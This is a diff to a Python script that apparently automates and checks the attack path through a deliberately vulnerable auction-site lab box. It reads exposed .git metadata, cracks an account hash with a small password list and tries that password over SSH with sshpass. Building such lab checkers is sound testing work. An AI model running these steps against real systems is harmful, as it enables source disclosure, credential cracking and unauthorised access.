@@ -102,6 +102,14 @@ def bid(amount):
     if not result.get("success"):
         raise RuntimeError(f"Bid {amount} failed: {result}")
 
+git_head = request("/.git/HEAD")
+git_config = request("/.git/config")
+if not git_head.strip().startswith("ref: refs/heads/master"):
+    raise RuntimeError(f"Unexpected exposed Git HEAD: {git_head!r}")
+if "gavel@trytopwn.invalid" not in git_config:
+    raise RuntimeError("Exposed Git config did not match the source snapshot")
+print("PASS: public .git metadata exposes the application source history", flush=True)
+
 print("[1/4] Register and authenticate a normal user", flush=True)
 request("/register.php", {"username": "student", "password": "student-pass-2026"})
 login("student", "student-pass-2026")
@@ -161,6 +169,34 @@ password = next((candidate for candidate in ("password", "auctioneer", "midnight
                  if verify_password(candidate, password_hash)), None)
 if password != "midnight1":
     raise RuntimeError(f"Could not recover auctioneer password from extracted hash {password_hash!r}")
+
+# The account is valid for local su, but sshd explicitly denies remote login.
+# Test this from the independent attacker rather than only grepping sshd_config.
+import socket
+import subprocess
+with socket.create_connection(("gavel-target", 22), timeout=5):
+    pass
+ssh_env = dict(os.environ, SSHPASS=password)
+ssh_attempt = subprocess.run(
+    [
+        "sshpass", "-e", "ssh",
+        "-o", "StrictHostKeyChecking=no",
+        "-o", "UserKnownHostsFile=/dev/null",
+        "-o", "PreferredAuthentications=password",
+        "-o", "PubkeyAuthentication=no",
+        "-o", "NumberOfPasswordPrompts=1",
+        "-o", "ConnectTimeout=5",
+        "auctioneer@gavel-target", "id -un",
+    ],
+    env=ssh_env, text=True, capture_output=True, timeout=10,
+)
+if ssh_attempt.returncode == 0 or "Permission denied" not in ssh_attempt.stderr:
+    raise RuntimeError(
+        "sshd did not reject the valid auctioneer password as required: "
+        f"rc={ssh_attempt.returncode}, stderr={ssh_attempt.stderr!r}"
+    )
+print("PASS: sshd rejects auctioneer despite valid password; local su remains the intended transition", flush=True)
+
 login("auctioneer", password)
 auctioneer_inventory = request("/inventory.php")
 if not ("Haunted Quill" in auctioneer_inventory and
